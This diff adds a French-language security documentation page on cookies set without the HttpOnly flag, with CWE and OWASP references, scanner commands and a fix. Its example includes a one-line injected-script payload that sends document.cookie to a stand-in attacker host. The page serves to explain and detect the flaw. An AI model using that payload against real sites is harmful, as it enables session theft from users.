@@ -1,0 +1,50 @@
+---
+title: "Cookie sans HttpOnly"
+description: "Un cookie est défini sans l'attribut HttpOnly : les scripts de la page, y compris injectés, peuvent le lire."
+vulnerability:
+  finding: "cookie-missing-httponly"
+  severity: "Medium"
+  tools: ["vulnapi","proxyaudit"]
+  owasp: [{"text":"OWASP API8:2023 Security Misconfiguration","href":"https://owasp.org/API-Security/editions/2023/en/0xa8-security-misconfiguration/"}]
+  cwe: [{"text":"CWE-1004: Sensitive Cookie Without 'HttpOnly' Flag","href":"https://cwe.mitre.org/data/definitions/1004.html"}]
+  checks: {"vulnapi":["misconfiguration.http_cookies_not_http_only"],"proxyaudit":["proxy.headers.cookie_flags"]}
+  cvss: {"score":"5.1","vector":"CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:A/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N"}
+  tags: ["cookies"]
+---
+Un cookie est défini sans l'attribut HttpOnly : les scripts de la page, y compris injectés, peuvent le lire.
+
+## Exemple
+
+Un cookie de session sans `HttpOnly` est lisible par tout script de la page : une seule faille XSS suffit à le divulguer :
+
+```http
+Set-Cookie: session=9f8e7d6c; Path=/; Secure              # script can read it
+// in an injected script
+fetch('https://evil.example/?c=' + document.cookie)
+```
+
+## Comment le détecter ?
+
+### Avec VulnAPI
+
+Pour ne tester que cette vulnérabilité, sélectionnez ses contrôles avec `--scans` :
+
+```bash
+vulnapi scan curl [url] --scans misconfiguration.http_cookies_not_http_only
+```
+
+### Avec ProxyAudit
+
+Analysez le reverse proxy ou la passerelle d'API :
+
+```bash
+proxyaudit scan [url]
+```
+
+## Quel est l'impact ?
+
+Une faille de cross-site scripting devient un vol de session : le JavaScript injecté lit le cookie avec `document.cookie` et l'envoie à l'attaquant.
+
+## Comment corriger ?
+
+Ajoutez `HttpOnly` à chaque cookie dont les scripts n'ont pas besoin, en commençant par les cookies de session : `Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Lax`.
